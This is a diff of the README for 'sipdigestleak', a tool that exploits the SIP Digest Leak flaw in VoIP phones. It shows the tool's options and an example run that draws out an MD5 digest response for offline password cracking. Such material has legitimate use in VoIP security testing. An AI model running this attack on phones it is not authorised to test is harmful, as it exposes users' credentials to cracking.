@@ -18,42 +18,66 @@ Script                                                         Phone
 
 # Usage #
 ```
-$ perl sipdigestleak.pl
+$ python3 sipdigestleak.py -h
 
-SipDigestLeak - by Pepelux <pepeluxx@gmail.com>
--------------
+usage: sipdigestleak.py [-h] [-i IPADDR] [-r RPORT] [-p PROTO] [-d DOMAIN] [-cd CONTACT_DOMAIN] [-fn FROM_NAME] [-fu FROM_USER] [-fd FROM_DOMAIN] [-tn TO_NAME] [-tu TO_USER]
+                        [-td TO_DOMAIN] [-ua USER_AGENT] [-o OFILE]
 
-Usage: perl sipdigestleak.pl -h <host> [options]
- 
-== Options ==
--fu  <string>    = From User (by default 100)
--fn  <string>    = From Name
--tu  <string>    = To User (by default 100)
--l  <integer>    = Local port (default: 5070)
--r  <integer>    = Remote port (default: 5060)
--ua <string>     = Customize the UserAgent
--sd <filename>   = Save data in a format SIPDump file
--v               = Verbose (trace information)
--version         = Show version and search for updates
- 
-== Examples ==
-$ perl sipdigestleak.pl -h 192.168.0.1
-$ perl sipdigestleak.pl -h 192.168.0.1 -r 5080 -v
-\$ perl $0 -h 192.168.0.1 -sd data.txt
-\$ perl $0 -h 192.168.0.1 -fu 666666666 -fn Devil
+
+░██████╗██╗██████╗░  ██████╗░██╗░██████╗░███████╗░██████╗████████╗  ██╗░░░░░███████╗░█████╗░██╗░░██╗
+██╔════╝██║██╔══██╗  ██╔══██╗██║██╔════╝░██╔════╝██╔════╝╚══██╔══╝  ██║░░░░░██╔════╝██╔══██╗██║░██╔╝
+╚█████╗░██║██████╔╝  ██║░░██║██║██║░░██╗░█████╗░░╚█████╗░░░░██║░░░  ██║░░░░░█████╗░░███████║█████═╝░
+░╚═══██╗██║██╔═══╝░  ██║░░██║██║██║░░╚██╗██╔══╝░░░╚═══██╗░░░██║░░░  ██║░░░░░██╔══╝░░██╔══██║██╔═██╗░
+██████╔╝██║██║░░░░░  ██████╔╝██║╚██████╔╝███████╗██████╔╝░░░██║░░░  ███████╗███████╗██║░░██║██║░╚██╗
+╚═════╝░╚═╝╚═╝░░░░░  ╚═════╝░╚═╝░╚═════╝░╚══════╝╚═════╝░░░░╚═╝░░░  ╚══════╝╚══════╝╚═╝░░╚═╝╚═╝░░╚═╝
+
+    █▀█ █▀▀ █▀█ █▀▀ █░░ █░█ ▀▄▀
+BY  █▀▀ ██▄ █▀▀ ██▄ █▄▄ █▄█ █░█
+
+ -= Exploit the SIP Digest Leak vulnerability =-
+
+optional arguments:
+  -h, --help                                      show this help message and exit
+  -i IPADDR, --ip IPADDR                          Target IP address
+  -r RPORT, --remote_port RPORT                   Remote port (default: 5060)
+  -p PROTO, --proto PROTO                         Protocol: udp|tcp (default: udp)
+  -d DOMAIN, --domain DOMAIN                      SIP Domain or IP address. Ex: my.sipserver.com (default: target IP address)
+  -cd CONTACT_DOMAIN, --contact_domain CONTACT_DOMAIN
+                                                  Domain or IP address for Contact header. Ex: 10.0.1.2
+  -fn FROM_NAME, --from_name FROM_NAME            From Name. Ex: Bob
+  -fu FROM_USER, --from_user FROM_USER            From User (default: 100)
+  -fd FROM_DOMAIN, --from_domain FROM_DOMAIN      From Domain. Ex: 10.0.0.1
+  -tn TO_NAME, --to_name TO_NAME                  To Name. Ex: Alice
+  -tu TO_USER, --to_user TO_USER                  To User (default: 100)
+  -td TO_DOMAIN, --to_domain TO_DOMAIN            To Domain. Ex: 10.0.0.1
+  -ua USER_AGENT, --user_agent USER_AGENT         User-Agent header (default: pplsip)
+  -o OFILE, --output-file OFILE                   Save digest to file in SipCrack format
+
+
+The SIP Digest Leak is a vulnerability that affects a large number of SIP Phones, including both hardware
+and software IP Phones as well as phone adapters (VoIP to analogue). The vulnerability allows leakage of
+the Digest authentication response, which is computed from the password. An offline password attack is then
+possible and can recover most passwords based on the challenge response.
 ```
 
 # Example #
 ```
-$ perl sipdigestleak.pl -h 192.168.1.127
-[+] Connecting to 192.168.1.127
-[+] Sending INVITE 100 => 100
-[-] 100 Trying
-[-] 180 Ringing
-[-] 200 OK
-[+] Sending ACK
-[+] Waiting for the BYE message
-[-] BYE received
-[+] Sending 407 Proxy Authentication Required
-[-] Auth: Digest username="testuser", realm="asterisk", nonce="treu3t1u", uri="sip:100@192.168.1.129:58134;transport=udp", response="c903022ba520f48292c24ddb376ba8a4", algorithm=MD5
+$ python3 sipdigestleak.py -i 192.168.2.235
+
+[!] Target: 192.168.2.235:5060/UDP
+[!] Caller: 100
+[!] Callee: 100
+
+[=>] Request INVITE
+[<=] Response 100 Trying
+[<=] Response 180 Ringing
+[<=] Response 200 OK
+[=>] Request ACK
+	... waiting for BYE ...
+[<=] Received BYE
+[=>] Request 407 Proxy Authentication Required
+[<=] Received BYE with digest
+[=>] Request 200 Ok
+
+Auth=Digest username="pepelux", realm="asterisk", nonce="lcwnqoz0", uri="sip:100@192.168.2.220:56583;transport=UDP", response="31fece0d4ff6fd524c1d4c9482e99bb2", algorithm=MD5
 ```
